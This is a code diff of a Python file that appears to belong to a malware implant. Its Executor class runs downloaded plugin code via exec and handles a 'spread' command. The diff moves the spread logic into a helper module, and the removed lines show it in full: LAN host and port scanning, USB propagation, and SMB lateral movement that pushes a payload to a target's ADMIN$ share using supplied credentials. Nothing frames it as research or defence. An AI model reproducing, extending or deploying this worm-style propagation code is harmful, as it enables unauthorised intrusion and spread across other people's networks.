@@ -8,7 +8,6 @@ import shutil
 import socket
 import subprocess
 import sys
-import tempfile
 import threading
 import time
 
@@ -490,7 +489,8 @@ class Executor:
 
         try:
             code = compile(src, "<pack:%s>" % (name or "?"), "exec")
-            ns = {"__name__": "yj_pack_" + (name or "anon"), "__builtins__": __builtins__}
+            ns = {"__name__": "yj_pack_" + (name or "anon"), "__builtins__": __builtins__,
+                  "__package__": __package__}
             exec(code, ns)
         except Exception as exc:
             emit(("编译/执行失败: %s: %s\n" % (type(exc).__name__, exc)).encode(),
@@ -553,36 +553,4 @@ class Executor:
 
     # ------------------------------------------------------------- 传播 --
     def _cmd_spread(self, args, emit):
-        mode = (args.get("mode") or "lan").lower()
-        if mode == "lan":
-            cidr = args.get("cidr") or None
-            timeout = float(args.get("timeout") or 0.6)
-            res = ops.lan_scan(cidr=cidr, timeout=timeout)
-            lines = ["本机 %s  网段 %s  存活 %d 台"
-                     % (res["local_ip"], res["segment"], len(res["hosts"])), ""]
-            for h in res["hosts"]:
-                lines.append("%-15s  开放: %s"
-                             % (h["ip"], ",".join(str(p) for p in h["ports"])))
-            emit(("\n".join(lines) + "\n").encode(), eof=True)
-            return
-        if mode == "usb":
-            msg = ops.usb_spread(poll=int(args.get("poll") or 30))
-            emit((msg + "\n").encode(), eof=True)
-            return
-        if mode == "smb":
-            host = args.get("host")
-            if not host:
-                emit("缺少 host=<IP>\n".encode(), eof=True, status=3)
-                return
-            res = ops.smb_lateral(host, user=args.get("user", ""),
-                                  password=args.get("pass", ""),
-                                  payload=args.get("payload") or None,
-                                  share=args.get("share") or "ADMIN$")
-            lines = ["SMB 横向 %s -> %s" % (host, "成功" if res["ok"] else "失败")]
-            for name, rc, out in res["steps"]:
-                lines.append("  [%s] rc=%s %s" % (name, rc, out))
-            emit(("\n".join(lines) + "\n").encode(), eof=True,
-                 status=0 if res["ok"] else 3)
-            return
-        emit(("未知 spread 模式: %s（可用 lan / usb / smb）\n" % mode).encode(),
-             eof=True, status=3)
+        return ops.spread_cmd(self, args, emit)
